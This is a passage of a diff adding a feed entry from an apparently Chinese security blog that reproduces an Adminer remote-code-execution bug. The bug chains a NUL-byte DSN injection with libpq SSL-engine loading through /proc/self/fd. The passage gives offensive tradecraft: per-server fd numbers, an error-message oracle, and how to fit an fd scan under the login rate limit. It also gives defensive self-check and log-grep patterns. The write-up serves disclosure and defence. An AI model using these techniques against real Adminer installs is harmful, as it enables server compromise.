+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;php -n -S&lt;/code&gt; （关 opcache）&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;5&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;少了 opcache 占的 3，整体前移一位&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;nginx 1.26 + php-fpm 8.4&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;6&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;fd 4 是管道：dlopen 卡  &lt;code&gt;pipe_read&lt;/code&gt; ，worker 永久卡死&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Apache 2.4.72 prefork + mod_php&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;9&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;2=error.log，8=access.log，9=temp；fd 4/5 是管道，2 个 child 卡死&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;公告里的 Docker /fpm/ Apache&lt;/td&gt;
+&lt;td&gt;6 / 5 / 11&lt;/td&gt;
+&lt;td&gt;只在它测的那套环境成立，照抄会失败&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798235985693-ev0ec-fig3_fd.png?v=1&#34; alt=&#34;三种 SAPI 的 fd 号矩阵与报错 oracle&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;两个可复用的点：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;报错文本就是 oracle&lt;/strong&gt;。错的 fd 回  &lt;code&gt;could not load SSL engine &amp;quot;/proc/self/fd/5&amp;quot;: could not load the shared library&lt;/code&gt; ；对的 fd 配上合法 ELF .so 回  &lt;code&gt;… could not bind to the requested symbol name&lt;/code&gt; —— 这句说明文件已经 dlopen 成功、只是找不到 engine 符号，构造器早就跑完了。扫 3..14 只有 6 落在这类。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;有些 fd 是管道，猜错会卡住 worker&lt;/strong&gt;。Apache 的 fd 4/5、php-fpm 的 fd 4 上做  &lt;code&gt;ENGINE_by_id&lt;/code&gt; ， &lt;code&gt;dlopen()&lt;/code&gt;  会一直读阻塞在  &lt;code&gt;pipe_read&lt;/code&gt; （ &lt;code&gt;ps -o wchan&lt;/code&gt;  能看到），客户端 20s 超时后服务端 worker 仍不释放；实测 2 个 Apache child 和 1 个 php-fpm worker 就这么没了。所以盲扫要给单请求超时、别把 worker 池打光。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;临时文件的生成条件是 body &amp;gt; 16 KB（ &lt;code&gt;SAPI_POST_BLOCK_SIZE = 0x4000&lt;/code&gt; ），文件名  &lt;code&gt;mkstemp&lt;/code&gt;  后立即 unlink，只能经  &lt;code&gt;/proc/self/fd/N&lt;/code&gt;  打开；上传和触发必须在同一个请求里。 同一 SAPI 下号很稳：8 并发、20 KB / 80 KB / 1 MB 三种 body、连续多次请求，fd 都不变；会挪号的只有 SAPI、opcache 和扩展布局。&lt;/p&gt;
+&lt;h2 id=&#34;限额30-次-30-分钟-ip扫-18-个-fd-刚好够&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#限额30-次-30-分钟-ip扫-18-个-fd-刚好够&#34;&gt;#&lt;/a&gt; 限额：30 次 / 30 分钟 / IP，扫 18 个 fd 刚好够&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;auth.inc.php:12-62&lt;/code&gt;  的  &lt;code&gt;add_invalid_login()&lt;/code&gt;  /  &lt;code&gt;check_invalid_login()&lt;/code&gt;  把失败次数记在临时目录的  &lt;code&gt;adminer-invalid&lt;/code&gt;  JSON 里，键是  &lt;code&gt;bruteForceKey()&lt;/code&gt;  返回的  &lt;code&gt;$_SERVER[&amp;quot;REMOTE_ADDR&amp;quot;]&lt;/code&gt; ，窗口 30 分钟、 &lt;code&gt;$invalid[1] &amp;gt; 29&lt;/code&gt;  即拦。实测：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;一次完整探针（3 个 HTTP 请求，其中 1 次连接失败）计数只 &lt;strong&gt;+1&lt;/strong&gt;（计数文件从空变  &lt;code&gt;&amp;#123;&amp;quot;127.0.0.1&amp;quot;:[1798235407,1]&amp;#125;&lt;/code&gt; ）；登录 POST 的 303 本身不计数。&lt;/li&gt;
+&lt;li&gt;扫 fd 3..20 共 18 个探针，落在 30 次限额内，还剩 12 次缓冲；第 30 次起直接回  &lt;code&gt;Too many unsuccessful logins, try again in N minute(s).&lt;/code&gt; ，连库都不再连。&lt;/li&gt;
+&lt;li&gt;失败后  &lt;code&gt;auth_error()&lt;/code&gt;  会把 session 里的 pwds 置 null，&lt;strong&gt;同一 session 第二次请求就不再连库&lt;/strong&gt; —— 每个探针都要重新 GET token → POST auth → POST 攻击请求，共 54 个请求。&lt;/li&gt;
+&lt;li&gt;限速只看  &lt;code&gt;REMOTE_ADDR&lt;/code&gt; ：改  &lt;code&gt;X-Forwarded-For&lt;/code&gt;  无效；放在反代 / CDN 后面时所有访客共用一个计数桶，扫号更容易挤爆限额，反过来也能被用来把管理员自己挡 30 分钟。&lt;/li&gt;
+&lt;li&gt;如果知道 fd（例如官方镜像默认 6），一次就中，限额根本不是障碍。&lt;/li&gt;
+&lt;li&gt;哪怕不挑号、从 3 顺序扫到 20，18 次探针也塞得进 30 次限额 —— 作者公告里的 PoC 只试一次（镜像里 fd=6），对攻击者来说所谓「登录限制」只是多等几分钟的事。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798235990603-pey5c-fig5_budget.png?v=1&#34; alt=&#34;限额账本：30 次/30 分钟，18 个探针的预算&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;官方-docker-镜像latest-仍是-632默认路径直中&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#官方-docker-镜像latest-仍是-632默认路径直中&#34;&gt;#&lt;/a&gt; 官方 Docker 镜像：latest 仍是 6.3.2，默认路径直中&lt;/h2&gt;
+&lt;p&gt;查 Docker Hub  &lt;code&gt;library/adminer&lt;/code&gt; （12-26）：没有 6.3.4 标签； &lt;code&gt;latest&lt;/code&gt;  与  &lt;code&gt;6.3.2&lt;/code&gt;  的镜像配置都是  &lt;code&gt;ADMINER_VERSION=6.3.2&lt;/code&gt; 、 &lt;code&gt;PHP_VERSION=8.6.1&lt;/code&gt; ，基镜  &lt;code&gt;php:8.6-alpine&lt;/code&gt; ，创建于 2026-12-17 15:19 UTC。把镜像层拉下来看：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;扩展目录里只有  &lt;code&gt;pdo_pgsql / pdo_sqlite / pdo_odbc / pdo_dblib / mysqli / sodium&lt;/code&gt; ——&lt;strong&gt; 没有  &lt;code&gt;pgsql.so&lt;/code&gt; &lt;/strong&gt;，所以默认就走 PdoDb，不需要  &lt;code&gt;ext=pdo&lt;/code&gt; ；&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;/usr/lib/libpq.so.5.19&lt;/code&gt;  带  &lt;code&gt;could not load SSL engine&lt;/code&gt;  字符串，engine 支持在；&lt;/li&gt;
+&lt;li&gt;镜像里的  &lt;code&gt;adminer.php&lt;/code&gt;  sha256 与 GitHub v6.3.2 发布件一致（ &lt;code&gt;ce483970…&lt;/code&gt; ）。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;也就是说，照官网  &lt;code&gt;docker run adminer&lt;/code&gt;  起来的实例，默认配置就满足 RCE 的全部前提（Web 服务器能连到你的假 PG、临时目录可执行）。&lt;/p&gt;
+&lt;h2 id=&#34;影响面-自查与缓解&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#影响面-自查与缓解&#34;&gt;#&lt;/a&gt; 影响面、自查与缓解&lt;/h2&gt;
+&lt;p&gt;时间线（图 4）：6.3.0（11-03）→ 6.3.1（11-20，只修 pgsql 扩展分支）→ 6.3.2（12-04）→ 官方镜像构建（12-17）→ 6.3.3（12-18）→ 6.3.4 修复（12-25 10:15Z）→ GHSA 公开（10:24Z）。6.3.1 到 6.3.4 之间， &lt;code&gt;?ext=pdo&lt;/code&gt;  这条绕行路开了 35 天。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798235556504-qi4vu-fig4_timeline.png?v=1&#34; alt=&#34;发布修复时间线&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;实际暴露面不小：官网  &lt;code&gt;docker run adminer&lt;/code&gt; 、单文件  &lt;code&gt;php -S&lt;/code&gt; 、以及把 nginx/Apache 反代到 php-fpm /mod_php 的小团队后台，只要  &lt;code&gt;?ext=pdo&lt;/code&gt;  和  &lt;code&gt;db&lt;/code&gt;  参数原样透传给 PHP（nginx 的  &lt;code&gt;$args&lt;/code&gt;  默认都传），就都满足条件。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;影响范围&lt;/strong&gt;：GHSA 写 affected  &lt;code&gt;≤ 6.3.3&lt;/code&gt; 。本机实测确认 5.2.1、6.3.0、6.3.1、6.3.2、6.3.3 都可（PDO 路径；Debian 需  &lt;code&gt;ext=pdo&lt;/code&gt; ，官方镜像默认），6.3.4 不可。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;前提&lt;/strong&gt;： &lt;code&gt;pdo_pgsql&lt;/code&gt;  在；Web 服务器能连到攻击者的假 PG 主机；临时目录非  &lt;code&gt;noexec&lt;/code&gt; ；libpq 编了 engine 支持且 OpenSSL 没关 engines。自查： &lt;code&gt;strings $(ldconfig -p | awk &#39;/libpq\.so\.5/&amp;#123;print $NF; exit&amp;#125;&#39;) | grep &#39;could not load SSL engine&#39;&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;流量侧线索&lt;/strong&gt;：access log 里  &lt;code&gt;db=…%00&lt;/code&gt;  且  &lt;code&gt;username&lt;/code&gt;  带  &lt;code&gt;sslmode=&lt;/code&gt; / &lt;code&gt;sslcert=&lt;/code&gt; / &lt;code&gt;sslkey=&lt;/code&gt; ；或者 &amp;gt;16 KB 的  &lt;code&gt;application/octet-stream&lt;/code&gt;  body 打到  &lt;code&gt;/?ext=pdo&lt;/code&gt; 。可以直接  &lt;code&gt;grep -E &#39;db=[^&amp;amp;]*%00&#39; access.log&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;缓解&lt;/strong&gt;：升 6.3.4（或应用  &lt;code&gt;PdoDb::dsn()&lt;/code&gt;  的 NUL 检查）。不能升就前置 HTTP 认证（公告实测  &lt;code&gt;login-ip&lt;/code&gt;  插件挡不住），或在 WAF 拒绝查询串里的  &lt;code&gt;%00&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;附带边界&lt;/strong&gt;：这条链要求 OpenSSL 还有 engine（3.x 保留），且需要  &lt;code&gt;ENGINE_by_id()&lt;/code&gt;  接受带  &lt;code&gt;/&lt;/code&gt;  的名字；换成关闭 engine 的 OpenSSL 编译（ &lt;code&gt;no-engine&lt;/code&gt; ）或 libpq 未编  &lt;code&gt;USE_SSL_ENGINE&lt;/code&gt; ， &lt;code&gt;sslkey&lt;/code&gt;  只会被当文件名读，打不通。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id=&#34;参考&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#参考&#34;&gt;#&lt;/a&gt; 参考&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;GHSA-ppcf-545x-q33p：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3ZyYW5hL2FkbWluZXIvc2VjdXJpdHkvYWR2aXNvcmllcy9HSFNBLXBwY2YtNTQ1eC1xMzNw&#34;&gt;https://github.com/vrana/adminer/security/advisories/GHSA-ppcf-545x-q33p&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;Adminer v6.3.4 release notes：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3ZyYW5hL2FkbWluZXIvcmVsZWFzZXMvdGFnL3Y2LjMuNA==&#34;&gt;https://github.com/vrana/adminer/releases/tag/v6.3.4&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;php-src  &lt;code&gt;ext/pdo/pdo_dbh.c&lt;/code&gt; （DSN 截断）：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3BocC9waHAtc3JjL2Jsb2IvUEhQLTguNC9leHQvcGRvL3Bkb19kYmguYyNMNDYyLUw0NjM=&#34;&gt;https://github.com/php/php-src/blob/PHP-8.4/ext/pdo/pdo_dbh.c#L462-L463&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;php-src  &lt;code&gt;ext/pdo_pgsql/pgsql_driver.c&lt;/code&gt; （追加 user/password）：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3BocC9waHAtc3JjL2Jsb2IvUEhQLTguNC9leHQvcGRvX3Bnc3FsL3Bnc3FsX2RyaXZlci5jI0wxNTM0LUwxNTQ3&#34;&gt;https://github.com/php/php-src/blob/PHP-8.4/ext/pdo_pgsql/pgsql_driver.c#L1534-L1547&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;PostgreSQL  &lt;code&gt;src/interfaces/libpq/fe-secure-openssl.c&lt;/code&gt; （sslkey engine 分支）：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3Bvc3RncmVzL3Bvc3RncmVzL2Jsb2IvUkVMXzE5XzAvc3JjL2ludGVyZmFjZXMvbGlicHEvZmUtc2VjdXJlLW9wZW5zc2wuYyNMMTE1MS1MMTIwMA==&#34;&gt;https://github.com/postgres/postgres/blob/REL_19_0/src/interfaces/libpq/fe-secure-openssl.c#L1151-L1200&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;Adminer 6.3.4 diff（ &lt;code&gt;adminer/include/pdo.inc.php&lt;/code&gt; ）：&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9naXRodWIuY29tL3ZyYW5hL2FkbWluZXIvY29tcGFyZS92Ni4zLjMuLi52Ni4zLjQ=&#34;&gt;https://github.com/vrana/adminer/compare/v6.3.3...v6.3.4&lt;/span&gt;&lt;/li&gt;
+&lt;/ul&gt;
+</content>
+        <category term="Adminer" />
+        <category term="PostgreSQL" />
+        <category term="PDO" />
+        <category term="libpq" />
+        <category term="OpenSSL" />
+        <category term="NUL byte" />
+        <category term="RCE" />
+        <category term="漏洞复现" />
+        <updated>2026-12-25T22:00:20.000Z</updated>
+    </entry>
+</feed>
